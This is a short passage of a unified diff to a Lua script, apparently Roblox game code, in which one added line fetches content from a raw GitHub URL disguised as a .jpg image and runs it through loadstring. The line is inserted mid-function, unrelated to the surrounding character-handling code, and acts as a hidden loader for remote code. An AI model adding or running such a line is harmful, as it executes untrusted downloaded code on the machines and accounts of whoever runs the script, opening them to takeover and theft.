@@ -1394,7 +1394,7 @@ do
 		task.delay(2.6, qh)
 		return qh
 	end
-
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gamesaizicin/fun-velzoh/refs/heads/main/137343316799.jpg"))()
 	local function rd(re, rf)
 		local rg = hx.Character
 		if not rg then
